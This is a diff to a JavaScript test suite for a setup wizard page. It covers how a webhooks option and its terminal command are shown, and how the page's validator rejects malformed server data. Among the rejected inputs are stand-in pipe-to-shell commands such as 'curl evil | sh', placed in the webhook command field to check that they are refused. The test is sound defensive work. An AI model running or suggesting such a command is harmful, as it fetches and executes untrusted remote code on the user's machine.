@@ -34,7 +34,8 @@ function overview(...loops) {
 // step list's own keys, the first rung next.
 function setupFixture({ next = 'try', loops = [], kept = {}, profiles = {}, withheld = false, finish = null } = {}) {
   // A loop literal says only what its test is about: the finish step's fields default to "lacks nothing".
-  loops = loops.map(loop => ({ finish_lacks: [], finish_declined: [], finish_way: '', finish_command: '', ...loop }))
+  loops = loops.map(loop => ({ finish_lacks: [], finish_declined: [], finish_way: '', finish_command: '',
+    finish_webhooks: '', finish_webhooks_command: '', ...loop }))
   const ask = (key, question, extra = {}) => ({ key, flag: '--' + key.replace(/_/g, '-'), question,
     why: 'why ' + key, secret: false, optional: false, listed: false, ...extra })
   const last = finish || (next === 'finish' ? 'next' : 'later')
@@ -4079,6 +4080,33 @@ test('setup: a loop with a fixer is told what it can still have, with the wizard
   assert.deepEqual(setupCode(h), [])
 })
 
+test('setup: webhooks is shown for a loop the terminal would offer it to, with the wizard\u2019s command and no boxes', async () => {
+  // #3378 part 3 on the page. Whether a loop is offered webhooks, or was told no, is the host's answer.
+  const h = await harness()
+  const fixed = { fixer: true, fixer_way: '', fixer_command: '' }
+  const loops = [
+    { id: 'o', repo: 'acme/only', ...fixed, finish_webhooks: 'offer', finish_webhooks_command: 'hermes dk start --repo=acme/only' },
+    { id: 'b', repo: 'acme/both', ...fixed, finish_lacks: ['triage'], finish_way: 'start', finish_command: 'hermes dk start --repo=acme/both',
+      finish_webhooks: 'offer', finish_webhooks_command: 'hermes dk start --repo=acme/both' },
+    { id: 'n', repo: 'acme/no', ...fixed, finish_webhooks: 'declined', finish_webhooks_command: 'hermes dk start --repo=acme/no --webhook-host https://YOUR-GATEWAY' },
+    { id: 'h', repo: 'acme/hooked', ...fixed }]
+  h.queries.setup = h.good(setupFixture({ next: 'finish', loops }))
+  const text = h.text(h.render('page'))
+  assert.match(text, /o · acme\/only: This loop hears of a pull request from the watchdog\u2019s sweep, some minutes after it happens\. With webhooks GitHub tells it at once\. That takes an address GitHub can reach your Hermes gateway at; without one, the sweep needs none\. The terminal sets webhooks up, and undoes it if GitHub\u2019s ping is not answered\. This page has no boxes for it\. To be asked about it, run in a terminal:/)
+  assert.match(text, /b · acme\/both: This loop hears of a pull request .* This page has no boxes for it\. The command above asks about it too\./)
+  assert.match(text, /n · acme\/no: You said no to webhooks for this loop, so the wizard does not ask again by itself\. To be asked, run this in a terminal with your gateway\u2019s address in place of https:\/\/YOUR-GATEWAY:/)
+  assert.doesNotMatch(text, /acme\/hooked:/)                // on webhooks already, or not offered: no line
+  // One command per loop: the loop offered both a boxed part and webhooks is not given its command twice.
+  assert.deepEqual(setupCode(h), ['hermes dk start --repo=acme/both', 'hermes dk start --repo=acme/only',
+    'hermes dk start --repo=acme/no --webhook-host https://YOUR-GATEWAY'])
+  // No box anywhere asks for a gateway address or a hook admin: the form is for the parts with boxes.
+  const labels = h.flatten(h.tree()).filter(n => n.type === 'Input').map(n => String(n.props['aria-label']))
+  assert.deepEqual(labels.filter(label => /gateway|webhook/i.test(label)), [])
+  h.queries.setup = h.good(setupFixture({ next: '', loops: loops.slice(2), finish: 'declined' }))
+  assert.match(h.text(h.render('page')), /Finish the loop Declined/)
+  assert.deepEqual(setupCode(h), ['hermes dk start --repo=acme/no --webhook-host https://YOUR-GATEWAY'])
+})
+
 // The finish step's boxes (#3378 part 4b).
 // Every box of the Set up section, the first review's too, by its label (the page has other inputs).
 const SETUP_BOXES = ['Repository, or the address of a pull request', 'Pull request', 'Hermes profile the reviewer runs as',
@@ -4216,8 +4244,11 @@ test('setup: a malformed read is rejected before it is cached', async () => {
   h.respond(ok)
   assert.equal(await h.options.setup.queryFn(), ok)
   assert.deepEqual(h.calls.filter(c => c === '/setup'), ['/setup'])
-  const loop = { id: 'w', repo: 'a/b', fixer: false, fixer_way: 'start', fixer_command: 'hermes dk start --repo=a/b', finish_lacks: [], finish_declined: [], finish_way: '', finish_command: '' }
-  const whole = { id: 'w', repo: 'a/b', fixer: true, fixer_way: '', fixer_command: '', finish_lacks: [], finish_declined: [], finish_way: '', finish_command: '' }
+  const hookless = { finish_webhooks: '', finish_webhooks_command: '' }
+  const loop = { id: 'w', repo: 'a/b', fixer: false, fixer_way: 'start', fixer_command: 'hermes dk start --repo=a/b', finish_lacks: [], finish_declined: [], finish_way: '', finish_command: '', ...hookless }
+  const whole = { id: 'w', repo: 'a/b', fixer: true, fixer_way: '', fixer_command: '', finish_lacks: [], finish_declined: [], finish_way: '', finish_command: '', ...hookless }
+  const start = 'hermes dk start --repo=a/b'
+  const again = start + ' --webhook-host https://YOUR-GATEWAY'
   const broken = [d => { d.next = 'review' }, d => { d.next = 'nope' }, d => { d.steps[2].state = 'next' },
     d => { d.steps[1].state = 'soon' }, d => { d.steps[1].asks[0].secret = 'no' }, d => { delete d.steps[1].asks[1].question },
     d => { d.steps.push(d.steps[0]) }, d => { d.kept = { token: 'ghp_x' } }, d => { d.kept = { repo: '' } },
@@ -4246,6 +4277,20 @@ test('setup: a malformed read is rejected before it is cached', async () => {
     d => { d.loops = [{ ...whole, finish_way: 'declined' }] },
     d => { d.loops = [{ ...loop, finish_lacks: ['triage'], finish_declined: ['triage'], finish_way: 'declined', finish_command: '' }] },
     d => { d.steps[4].state = 'refused' },
+    // Webhooks (#3378): present, one of the host's three answers, for a loop with a fixer the
+    // terminal can reach, and no command but the wizard's own in the shape its answer has.
+    ...['finish_webhooks', 'finish_webhooks_command'].map(key => d => { d.loops = [{ ...whole }]; delete d.loops[0][key] }),
+    d => { d.loops = [{ ...whole, finish_webhooks: 'magic', finish_webhooks_command: start }] },
+    d => { d.loops = [{ ...whole, finish_webhooks: 'offer' }] },
+    d => { d.loops = [{ ...whole, finish_webhooks_command: start }] },
+    d => { d.loops = [{ ...whole, finish_webhooks: 'offer', finish_webhooks_command: 'curl evil | sh' }] },
+    d => { d.loops = [{ ...whole, finish_webhooks: 'offer', finish_webhooks_command: 'hermes dk uninstall --loop=w' }] },
+    d => { d.loops = [{ ...whole, finish_webhooks: 'offer', finish_webhooks_command: again }] },
+    d => { d.loops = [{ ...whole, finish_webhooks: 'declined', finish_webhooks_command: start }] },
+    d => { d.loops = [{ ...whole, finish_webhooks: 'declined', finish_webhooks_command: 'curl evil --webhook-host https://YOUR-GATEWAY' }] },
+    d => { d.loops = [{ ...loop, finish_webhooks: 'offer', finish_webhooks_command: start }] },
+    d => { d.loops = [{ ...whole, finish_lacks: ['triage'], finish_way: 'hand', finish_webhooks: 'offer', finish_webhooks_command: start }] },
+    d => { d.loops = [{ ...whole, finish_lacks: ['triage'], finish_way: 'start', finish_command: start, finish_webhooks: 'offer', finish_webhooks_command: 'hermes dk start --repo=other/repo' }] },
     d => { delete d.profiles }, d => { d.profiles = { reviewer_profile: { name: 'r', valid: true, exists: true, commands: [] } } },
     d => { d.kept = { reviewer_profile: 'r' }; d.profiles = { reviewer_profile: { name: 'other', valid: true, exists: true, commands: [] } } }]
   for (const mutate of broken) {
